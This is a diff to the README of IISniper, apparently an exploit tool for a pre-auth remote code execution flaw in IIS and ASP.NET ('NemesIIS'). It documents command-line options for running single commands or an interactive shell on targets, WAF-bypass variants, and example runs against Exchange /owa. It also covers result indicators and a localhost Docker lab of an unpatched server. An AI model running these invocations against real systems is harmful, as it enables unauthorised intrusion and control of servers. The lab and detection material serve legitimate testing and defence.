@@ -63,8 +63,9 @@ cd IISniper
 # Run against a target
 python3 iisniper.py -u https://target.com --body --raw -v
 
-# Or install it as a command (PREFIX=/usr puts it in /usr/bin on Linux;
-# /usr/bin is read-only on macOS, so the default /usr/local/bin is used there)
+# Or install it: copies the tool to /opt/iisniper and links it into PREFIX/bin
+# (PREFIX=/usr puts the link in /usr/bin on Linux; /usr/bin is read-only on
+# macOS, so the default /usr/local/bin is used there)
 sudo ./install.sh
 iisniper -u https://target.com --body --raw -v
 ```
@@ -100,30 +101,44 @@ python3 iisniper.py -u https://target.com --body --raw --shell
 
 ```
 usage: iisniper.py [-h] -u URL [--timeout TIMEOUT] [--verify] [--json]
-                   [--depth DEPTH] [--scan] [--bypass] [-v] [--body] [--raw]
-                   [--cmd CMD] [--shell]
+                   [--walkout WALKOUT] [--scan] [--bypass] [-v] [--body]
+                   [--raw] [--cmd CMD] [--shell] [--proxy PROXY]
+                   [--base-path BASE_PATH] [--winsxs-file WINSXS_FILE]
+                   [--dry-run] [--nonce NONCE]
 
 NemesIIS (CVE-2026-142748) — Pre-Auth RCE for IIS + ASP.NET Framework
 
 options:
-  -u, --url URL         Target base URL (a path such as /owa is used as the application root)
+  -u, --url URL         Target base URL (its path, e.g. /owa, is the application root)
   --timeout TIMEOUT     Request timeout (default: 20)
-  --verify              Verify TLS certificate
+  --verify              Verify TLS cert
   --json                Output results as JSON
-  --depth DEPTH         Traversal depth (default: 14)
-  --walkout N           Number of /.../ segments used to leave the web root (default: 4; deep roots such as Exchange /owa need 8)
-  --scan                Scan all WinSxS paths and depths
-  --bypass              Try WAF bypass variants
+  --walkout N           /.../ segments used to leave the web root (default 8; raise only for roots deeper than 8 levels)
+  --scan                Scan all WinSxS paths
+  --bypass              Try quote/sep/token variants and all WinSxS paths
   -v, --verbose         Verbose output
   --body                Use body-based detection (dinosn style)
-  --raw                 Use raw sockets (bypass urllib)
+  --raw                 Use raw sockets
   --cmd CMD             Execute single command
   --shell               Interactive shell if vulnerable
-  --proxy HOST:PORT     HTTP proxy
-  --base-path PATH      Virtual directory base path (default: /)
-  --winsxs-file FILE    Custom WinSxS candidates file
+  --proxy HOST:PORT     HTTP proxy (HTTPS goes through CONNECT)
+  --base-path PATH      Application root instead of the path in --url, e.g. /owa
+  --winsxs-file FILE    Custom WinSxS candidates file ('#' starts a comment)
   --dry-run             Print requests without sending
-  --nonce HEX           Fixed nonce for reproducibility
+  --nonce TEXT          Fixed nonce for the check request (reproducibility)
+```
+
+### More Examples
+
+```bash
+# Exchange /owa: the path of the URL is used as the application root
+python3 iisniper.py -u https://mail.target.com/owa --body --raw --scan -v
+
+# Through an HTTP proxy such as Burp
+python3 iisniper.py -u https://target.com --body --raw --proxy 127.0.0.1:8080 -v
+
+# Show the requests that would be sent
+python3 iisniper.py -u https://target.com --body --dry-run --cmd whoami
 ```
 
 ---
@@ -187,11 +202,25 @@ Example:
 ╰─────────────────────────────────────
 ```
 
+### WAF in Front of the Target
+
+When a WAF answers with a block page instead of letting the request through, the tool reports
+that instead of `Not vulnerable`, because nothing was learned about the target itself:
+
+```
+╭─ Blocked by WAF (5 block pages)
+│  the exploit did not reach the target; patch status unknown
+╰─
+```
+
+With `--json` the count is in the `waf_blocked` field. Verify the patch level out-of-band in that case.
+
 ### Indicators
 
 | Indicator | Meaning |
 |-----------|---------|
 | `NEMESIIS-RCE:<hostname>` | Confirmed RCE, hostname retrieved |
+| `Blocked by WAF (N block pages)` | A WAF answered for the target; no conclusion about the patch status |
 | HTTP 200 + short body | Payload executed |
 | HTTP 400 | Request filtered/blocked |
 | HTTP 404 | Path not found or patched |
@@ -212,6 +241,29 @@ x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995c
 ```
 
 Use `--scan` to test all paths. With `--scan` or `--bypass`, the tool also tries the `ASP.NETWebAdminFiles/default.aspx` copies under `C:\Windows\Microsoft.NET\Framework[64]` (`v2.0.50727` and `v4.0.30319`).
+
+---
+
+## Lab
+
+`lab/lab.sh` builds an unpatched IIS in a Windows container and runs IISniper against it. It needs a
+Docker engine in Windows-container mode (Docker Desktop for Windows after "Switch to Windows
+containers", or Docker Engine on Windows Server); it cannot run on macOS or Linux.
+
+```bash
+lab/lab.sh up      # build the image, start the container on 127.0.0.1:8080
+lab/lab.sh test    # IISniper against the lab: check, then run whoami
+lab/lab.sh down
+```
+
+The image starts from `mcr.microsoft.com/windows/servercore/iis:20261110-windowsservercore-ltsc2019`, a
+build that predates the December 2026 .NET Framework fixes, and enables ASP.NET 4.x on the stock
+default site. `up` reads the `System.Web.dll` version inside the container, stops if the image already
+carries the fix, and writes the WinSxS `aspnet_webadmin` directory names it finds to
+`lab/winsxs-lab.txt`, which `test` passes with `--winsxs-file`. `LAB_OS=ltsc2022` selects the Windows
+Server 2022 base image; see the header of `lab/lab.sh` for the other settings.
+
+The lab is unpatched RCE, so its port is published on 127.0.0.1 only.
 
 ---
 
@@ -248,7 +300,10 @@ alert http any any -> any any (msg:"NemesIIS Exploit Attempt"; \
 IISniper/
 ├── iisniper.py          # Main exploit tool
 ├── winsxs.txt           # WinSxS directory candidates
-├── install.sh           # Installs iisniper into PREFIX/bin (default /usr/local)
+├── install.sh           # Copies the tool to /opt/iisniper and links it into PREFIX/bin
+├── lab/
+│   ├── Dockerfile       # Unpatched IIS target for Windows containers
+│   └── lab.sh           # Build, test and remove the lab
 ├── README.md            # This file
 ├── banner.jpg           # Repository banner
 ├── logo.jpg             # Project logo
